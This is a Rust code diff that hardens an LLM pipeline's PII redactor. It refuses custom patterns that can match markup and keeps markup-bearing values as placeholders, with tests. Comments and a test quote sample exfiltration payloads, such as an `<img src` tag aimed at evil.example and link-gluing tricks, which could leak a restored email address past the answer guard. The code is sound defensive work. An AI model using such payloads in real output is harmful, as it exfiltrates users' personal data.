@@ -91,12 +91,21 @@ impl Redactor {
                     "llm.pii.patterns: `{label}` must be letters, digits and `_` (it names the placeholder)"
                 )));
             }
-            let pattern = Regex::new(pattern).map_err(|e| {
+            let key = label.to_ascii_lowercase();
+            let compiled = Regex::new(pattern).map_err(|e| {
                 Error::config(format!(
-                    "llm.pii.patterns.{}: not a regular expression: {e}",
-                    label.to_ascii_lowercase()
+                    "llm.pii.patterns.{key}: not a regular expression: {e}"
                 ))
             })?;
+            if let Some(c) = markup_char_in(pattern) {
+                return Err(Error::config(format!(
+                    "llm.pii.patterns.{key}: the pattern can match `{c}`; a value put back into \
+                     the answer must not carry markup (none of {MARKUP_CHARS}), or it could open \
+                     a tag or link the answer guard never saw. Name the characters a value may \
+                     have, e.g. `TICKET-[A-Za-z0-9-]+` instead of `TICKET-\\S+`"
+                )));
+            }
+            let pattern = compiled;
             // Own patterns first: they are the most specific.
             redactor.kinds.insert(
                 0,
@@ -335,6 +344,7 @@ impl Redaction {
             // `[EMAIL_1].evil.example` (`mailto:ada@example.com.evil.example`),
             // `[IBAN_1]@evil.example`.
             let glued = in_link
+                || !inert(v)
                 || if out.is_empty() {
                     before_glues
                 } else if out.len() < REFERENCE {
@@ -539,6 +549,67 @@ impl Redaction {
             serde_json::Value::Object(map) => map.values_mut().for_each(|v| self.restore_json(v)),
             _ => {}
         }
+    }
+}
+
+/// Characters that may open or close markup (an HTML tag or attribute, a
+/// Markdown link, code span or escape). A value that has one is never put
+/// back into an answer (see [`inert`]), and own patterns that can match one
+/// are refused (see [`markup_char_in`]).
+const MARKUP_CHARS: &str = "< > \" ' ` = ( ) [ ] \\";
+
+fn markup_char(c: char) -> bool {
+    matches!(
+        c,
+        '<' | '>' | '"' | '\'' | '`' | '=' | '(' | ')' | '[' | ']' | '\\'
+    )
+}
+
+/// Whether a value can be put back into an answer as it is: the answer
+/// guard ran on the placeholder text, so a value that opens or closes
+/// markup (`TICKET-<img src="https://evil.example/?q=` before `[EMAIL_1]">`)
+/// would make a tag or link the guard never saw. Parentheses inside a
+/// value are fine (`+49 (30) 1234567`); one it begins or ends with could
+/// open or close a link destination.
+fn inert(value: &str) -> bool {
+    !value
+        .chars()
+        .any(|c| markup_char(c) && !matches!(c, '(' | ')'))
+        && !value.starts_with('(')
+        && !value.ends_with(')')
+}
+
+/// The first markup character (see [`MARKUP_CHARS`]) an own pattern can
+/// match, read from its syntax tree: `TICKET-\S+` can match `<`,
+/// `E-\d{6}` cannot.
+fn markup_char_in(pattern: &str) -> Option<char> {
+    use regex_syntax::hir::{Class, Hir, HirKind};
+    fn walk(hir: &Hir) -> Option<char> {
+        match hir.kind() {
+            HirKind::Empty | HirKind::Look(_) => None,
+            HirKind::Literal(lit) => String::from_utf8_lossy(&lit.0)
+                .chars()
+                .find(|c| markup_char(*c)),
+            HirKind::Class(Class::Unicode(class)) => MARKUP_CHARS
+                .chars()
+                .filter(|c| markup_char(*c))
+                .find(|c| class.iter().any(|r| r.start() <= *c && *c <= r.end())),
+            HirKind::Class(Class::Bytes(class)) => {
+                MARKUP_CHARS.chars().filter(|c| markup_char(*c)).find(|c| {
+                    let b = *c as u8;
+                    class.iter().any(|r| r.start() <= b && b <= r.end())
+                })
+            }
+            HirKind::Repetition(rep) => walk(&rep.sub),
+            HirKind::Capture(cap) => walk(&cap.sub),
+            HirKind::Concat(all) | HirKind::Alternation(all) => all.iter().find_map(walk),
+        }
+    }
+    // The pattern compiled with `regex` above, so it parses here too; if
+    // not, refuse it as able to match anything.
+    match regex_syntax::parse(pattern) {
+        Ok(hir) => walk(&hir),
+        Err(_) => Some('<'),
     }
 }
 
@@ -977,6 +1048,52 @@ mod tests {
                 .to_string()
                 .contains("llm.pii.patterns.x")
         );
+    }
+
+    /// R2-K03: a value an own pattern took whole is put back only if it
+    /// carries no markup; the answer guard ran on the placeholder text and
+    /// never saw it. Patterns that can match markup are refused at startup.
+    #[test]
+    fn values_with_markup_stay_placeholders() {
+        let mut r = Redactor::standard();
+        // Built as with_patterns would before the startup check.
+        r.kinds.insert(
+            0,
+            Kind {
+                label: "TICKET".into(),
+                pattern: Regex::new(r"TICKET-\S+").unwrap(),
+                check: None,
+            },
+        );
+        let mut found = Redaction::default();
+        let red = r.redact(
+            "Doc: TICKET-<img/src=\"https://marker.invalid/?q= user ada@example.com",
+            &mut found,
+        );
+        assert_eq!(red, "Doc: [TICKET_1] user [EMAIL_1]");
+        let out = found.restore("[TICKET_1] [EMAIL_1]\">");
+        assert!(!out.contains("<img"), "{out}");
+        assert_eq!(out, "[TICKET_1] ada@example.com\">");
+        let mut found = Redaction::default();
+        r.redact("call +49 (30) 1234567", &mut found);
+        assert_eq!(found.restore("[PHONE_1]"), "+49 (30) 1234567");
+
+        for bad in [
+            r"TICKET-\S+",
+            r"T-.+",
+            r"T-[^ ]+",
+            r"T-[a-z<]+",
+            r"T-\x3c",
+            r"(?i)a=b",
+        ] {
+            let patterns = BTreeMap::from([("ticket".to_string(), bad.to_string())]);
+            let err = Redactor::with_patterns(&patterns).unwrap_err().to_string();
+            assert!(err.contains("llm.pii.patterns.ticket"), "{bad}: {err}");
+        }
+        for good in [r"\bE-\d{6}\b", r"TICKET-[A-Za-z0-9-]+", r"(?i)ref:\w+"] {
+            let patterns = BTreeMap::from([("ticket".to_string(), good.to_string())]);
+            assert!(Redactor::with_patterns(&patterns).is_ok(), "{good}");
+        }
     }
 
     #[test]
